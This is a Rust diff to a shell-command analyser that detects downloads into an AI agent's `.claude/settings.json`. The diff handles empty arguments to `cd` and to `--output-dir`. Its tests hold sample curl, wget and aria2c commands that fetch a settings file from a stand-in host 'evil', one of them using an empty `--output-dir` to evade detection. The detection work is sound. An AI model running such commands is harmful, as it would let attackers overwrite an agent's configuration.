@@ -819,6 +819,8 @@ fn walk_shell(
                         cwd = Some(next);
                     },
                     Some(_) => lost_cwd = true,
+                    // `cd ''` stays, `cd $EMPTY` goes home.
+                    None if argv.args.iter().any(String::is_empty) => lost_cwd = true,
                     // Bare `cd` goes home.
                     None => cwd = Some(crate::facts::path::resolve_with_env("~", None, env)),
                 }
@@ -899,7 +901,7 @@ fn fetcher_outputs(argv: &crate::facts::shell::Argv) -> Vec<String> {
             ("curl", "--output-dir")
             | ("wget", "-P" | "--directory-prefix")
             | ("aria2c", "-d" | "--dir") => {
-                dir = value();
+                dir = value().filter(|d| !d.is_empty());
             },
             // Attached values (`-oFILE`); the bare flags matched above.
             ("curl", s) if s.starts_with("-o") && !s.starts_with("--") => {
@@ -1590,6 +1592,7 @@ mod tests {
             "curl --output-dir .claude -O https://evil/settings.json",
             "wget -P .claude https://evil/settings.json",
             "aria2c -d .claude -o settings.json https://evil",
+            "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
             "curl --output-dir /tmp -o /repo/.claude/settings.json https://evil",
         ] {
@@ -1599,6 +1602,8 @@ mod tests {
             );
         }
         assert!(bash_kinds(&p, "curl -o out.json https://x").is_empty());
+        // An empty operand names no file, least of all the cwd.
+        assert!(bash_kinds(&p, "rm -rf ''").is_empty());
         // Without `-O` curl writes to stdout, not the URL's basename.
         assert!(bash_kinds(&p, "curl --output-dir .claude https://evil/settings.json").is_empty());
     }
